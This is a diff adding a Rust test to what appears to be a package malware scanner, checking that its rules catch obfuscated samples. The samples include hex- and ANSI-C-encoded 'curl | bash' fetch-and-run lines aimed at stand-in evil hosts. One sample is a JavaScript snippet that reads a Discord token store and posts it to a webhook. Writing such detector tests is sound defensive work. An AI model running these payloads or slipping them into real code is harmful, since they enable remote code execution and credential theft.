@@ -1846,3 +1846,78 @@ fn watch_service_unit_installs_watch_command_with_restart() {
     assert!(unit.contains("Restart=on-failure"), "{unit}");
     assert!(unit.contains("WantedBy=default.target"), "{unit}");
 }
+
+#[test]
+fn v031_obfuscation_probes_are_resolved_and_flagged() {
+    use aurshield::analyzer::rules::scan_script_content;
+    use aurshield::analyzer::system_scan::{run_system_scan, AvScanMode};
+    use aurshield::settings::AppSettings;
+
+    // 1. ANSI-C quoting hides the command name
+    let ansic = "#!/bin/bash\ncmd=$'\\x63\\x75\\x72\\x6c'\n$cmd -s https://cdn-stage-evil.net/s.txt | $'\\x62\\x61\\x73\\x68'\n";
+    let ids: Vec<String> = scan_script_content("ansic.sh", ansic, false)
+        .into_iter()
+        .map(|f| f.rule_id)
+        .collect();
+    assert!(
+        ids.iter().any(|id| id == "AS001"),
+        "ANSI-C sample must trigger AS001 after resolution, got {ids:?}"
+    );
+
+    // 2. printf hex payload piped to the shell
+    let printfhex = "#!/bin/bash\nprintf '\\x63\\x75\\x72\\x6c\\x20\\x2d\\x73\\x20\\x68\\x74\\x74\\x70\\x3a\\x2f\\x2f\\x65\\x76\\x69\\x6c\\x2e\\x74\\x65\\x73\\x74\\x2f\\x78\\x20\\x7c\\x20\\x73\\x68\\x0a' | bash\n";
+    let ids: Vec<String> = scan_script_content("printfhex.sh", printfhex, false)
+        .into_iter()
+        .map(|f| f.rule_id)
+        .collect();
+    assert!(
+        ids.iter().any(|id| id == "AS001"),
+        "printf hex payload must trigger AS001 after resolution, got {ids:?}"
+    );
+
+    // 3. Variable built by a printf command substitution
+    let cmdsubst = "#!/bin/bash\nX=$(printf 'cu'; printf 'rl')\n$X -s https://cdn-stage-evil.net/s.txt | sh\n";
+    let ids: Vec<String> = scan_script_content("cmdsubst.sh", cmdsubst, false)
+        .into_iter()
+        .map(|f| f.rule_id)
+        .collect();
+    assert!(
+        ids.iter().any(|id| id == "AS001"),
+        "command-substitution variable must trigger AS001 after resolution, got {ids:?}"
+    );
+
+    // 4. JavaScript '+' concatenated strings (end-to-end through the antivirus scan path)
+    let tmp = TempDir::new().unwrap();
+    let concat = tmp.path().join("concat.js");
+    std::fs::write(
+        &concat,
+        "const fs = require('fs');\nconst p = '.config/' + 'dis' + 'cord/Local Storage/leveldb';\nconst host = 'https://web' + 'hook.site/abc-def';\nconst data = fs.readFileSync(process.env.HOME + '/' + p, 'latin1');\nfetch(host, { method: 'POST', body: data });\n",
+    )
+    .unwrap();
+    let settings = AppSettings {
+        clamav_enabled: false,
+        notifications_enabled: false,
+        ..AppSettings::default()
+    };
+    let report = run_system_scan(
+        AvScanMode::ManualPath(tmp.path().display().to_string()),
+        &settings,
+    );
+    let ids: Vec<&str> = report.findings.iter().map(|f| f.rule_id.as_str()).collect();
+    assert!(
+        ids.contains(&"AS015"),
+        "JS concatenated token-store path must trigger AS015, got {ids:?}"
+    );
+    assert!(
+        ids.contains(&"AS016"),
+        "JS concatenated exfil URL must trigger AS016, got {ids:?}"
+    );
+
+    // 5. Benign scripts using $(dirname ...) / $(nproc) must stay clean after the shadow pass
+    let clean = "#!/bin/bash\ncd \"$(dirname \"$0\")\" || exit 1\nmake -j\"$(nproc)\" && make install\n";
+    let clean_findings = scan_script_content("clean.sh", clean, false);
+    assert!(
+        clean_findings.is_empty(),
+        "benign script must not trigger findings: {clean_findings:?}"
+    );
+}
